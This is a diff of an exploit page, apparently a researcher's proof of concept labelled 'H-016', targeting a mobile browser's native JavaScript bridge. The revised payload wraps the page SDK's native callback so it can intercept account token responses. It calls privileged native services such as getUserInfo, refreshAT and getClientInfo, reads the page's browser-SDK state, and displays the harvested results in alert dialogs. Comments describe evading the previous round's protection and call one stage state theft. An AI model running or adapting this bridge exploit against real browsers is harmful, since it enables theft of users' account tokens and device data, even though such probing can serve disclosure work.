@@ -27,58 +27,87 @@ body{font-family:sans-serif;text-align:center;padding-top:60px;background:#f5f5f
 var RACE_URL = new URL('./race_feeds.html', location.href).href;
 var LATE_ROUNDS = [9000, 12000, 15000, 18000]; /* 晚场保险轮询时刻(ms) */
 
-/* 与race_feeds.html的payload保持一致（改需同步）——桥深探v2 */
+/* 与race_feeds.html的payload保持一致（改需同步）——PROBE3
+ * 上轮死因：campaign页SDK用defineProperty保护window.hwbr，
+ * payload里`window.hwbr = ...`赋值抛异常→整体静默死亡
+ * （日志证据：fallback commit了但无任何pl/ui/ci回调ID的invoke日志）
+ * 本轮：
+ *   1. 立即alert前置（对象dump在任何风险操作前弹出）
+ *   2. 分阶段异常隔离（单阶段死不掉全局）
+ *   3. hwbr描述符检测：可写则链式spy（记录+转发原handler——可截获
+ *      页面SDK自己的account.getUserInfo AT/ST回调！）；不可写则跳过
+ *   4. 自发invoke（account.getUserInfo等——即使回调丢失，
+ *      C++层"invoke service"日志即达证） */
 function WIN_PAYLOAD() {
-  if (window.__PROBE2_DONE) { return; }
-  window.__PROBE2_DONE = 1;
-  var R = { proof: 'PROBE2@' + location.href };
+  if (window.__PROBE3_DONE) { return; }
+  window.__PROBE3_DONE = 1;
+  var R = { proof: 'PROBE3@' + location.href };
   var out = '';
   var KEYS = ['_hwbrNative', 'arkWeb', 'hwbrowser', 'INTERFACE_HOST',
     'XL_Transcode_API', '_XL_Transcode_API_Bridge_',
-    'detectSimulatedClickRiskEnhanced', 'baizeWdk', 'pageMeta', 'registerSW'];
+    'detectSimulatedClickRiskEnhanced', 'baizeWdk', 'pageMeta'];
   for (var i = 0; i < KEYS.length; i++) {
     try {
       var v = window[KEYS[i]];
-      out += KEYS[i] + ' => ' + typeof v;
+      out += KEYS[i] + '=>' + typeof v;
       if (v !== null && v !== undefined) {
         try {
           var names = Object.getOwnPropertyNames(v);
-          out += ' [' + names.slice(0, 30).join(',') +
-            (names.length > 30 ? ' +' + (names.length - 30) + 'more' : '') + ']';
+          out += '[' + names.slice(0, 25).join(',') +
+            (names.length > 25 ? '+' + (names.length - 25) : '') + ']';
         } catch (e2) { }
       }
       out += '\n';
-    } catch (e) { out += KEYS[i] + ' => ERR\n'; }
+    } catch (e) { out += KEYS[i] + '=>ERR\n'; }
   }
-  window.hwbr = window.hwbr || {};
-  window.hwbr.callbackFromNative = function (id, ok, code, content, keep) {
-    try {
-      var s = (typeof content === 'string') ? content : JSON.stringify(content);
-      if (s && s.length > 500) { s = s.substring(0, 500) + '...(' + s.length + ' chars)'; }
-      R[id] = 'ok=' + ok + ' code=' + code + ' ' + s;
-    } catch (e) { R[id] = String(content); }
-  };
+  /* 阶段1：立即弹框（同步不可杀） */
+  document.title = 'PROBE3-PWNED@' + location.host;
+  try { alert('[H-016 P3-WIN] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  /* 阶段2：hwbr链式spy（可截获页面SDK自身的AT/ST回调） */
+  try {
+    if (window.hwbr && typeof window.hwbr.callbackFromNative === 'function') {
+      var orig = window.hwbr.callbackFromNative;
+      window.hwbr.callbackFromNative = function (id, ok, code, content, keep) {
+        try {
+          var s = (typeof content === 'string') ? content : JSON.stringify(content);
+          if (s && s.length > 600) { s = s.substring(0, 600) + '...(' + s.length + ')'; }
+          R['spy_' + id] = 'ok=' + ok + ' c=' + code + ' ' + s;
+        } catch (e4) { }
+        try { return orig.apply(this, arguments); } catch (e5) { }
+      };
+    } else {
+      window.hwbr = window.hwbr || {};
+      window.hwbr.callbackFromNative = function (id, ok, code, content) {
+        try {
+          var s = (typeof content === 'string') ? content : JSON.stringify(content);
+          if (s && s.length > 600) { s = s.substring(0, 600) + '...(' + s.length + ')'; }
+          R['cb_' + id] = 'ok=' + ok + ' c=' + code + ' ' + s;
+        } catch (e4) { }
+      };
+    }
+  } catch (e3) { R.spy = 'hwbr protected, skip'; }
+  /* 阶段3：自发invoke（每调用独立try） */
   function call(id, svc, act, args) {
     try { window._hwbrNative.invoke(svc, act, id, JSON.stringify(args), -1); }
     catch (e) { R[id] = 'ERR ' + e; }
   }
-  call('pl', 'app', 'getPluginList', []);
-  call('ci', 'browser', 'getClientInfo', []);
-  call('ph', 'browser', 'getPublicHttpHeader', []);
   call('ui', 'account', 'getUserInfo', []);
-  call('oa', 'device', 'getOaid', []);
-  call('st', 'app', 'getAppStatus', []);
-  /* 立即同步弹框（上轮败因：延迟2.5s弹框随页面重定向销毁） */
-  document.title = 'PROBE2-PWNED@' + location.host;
+  call('rat', 'account', 'refreshAT', []);
+  call('ph', 'browser', 'getPublicHttpHeader', []);
+  call('ci', 'browser', 'getClientInfo', []);
+  call('pl', 'app', 'getPluginList', []);
+  /* 阶段4：页面SDK状态窃取 */
   try {
-    alert('[H-016 PROBE2-WIN] ' + location.host +
-      '\n(invoke结果2.5s后第二弹框)\n' + out.substring(0, 1200));
-  } catch (e) { }
-  try { document.write('<pre>' + out.replace(/&/g, '&amp;').replace(/</g, '&lt;') + '</pre>'); } catch (e) { }
-  /* 第二弹框：invoke回调收集结果（JS realm跨document.write存活） */
+    R.hwbrowser_str = JSON.stringify(window.hwbrowser).substring(0, 800);
+  } catch (e6) {
+    try {
+      var hb = window.hwbrowser, ks = Object.keys(hb || {});
+      R.hwbrowser_keys = ks.join(',').substring(0, 400);
+    } catch (e7) { R.hwbrowser = 'ERR'; }
+  }
+  /* 阶段5：第二弹框收结果 */
   setTimeout(function () {
-    var dump = JSON.stringify(R, null, 1);
-    try { alert('[H-016 PROBE2-RESULT] ' + dump.substring(0, 1600)); } catch (e) { }
+    try { alert('[H-016 P3-RESULT] ' + JSON.stringify(R, null, 1).substring(0, 1800)); } catch (e) { }
   }, 2500);
 }
 
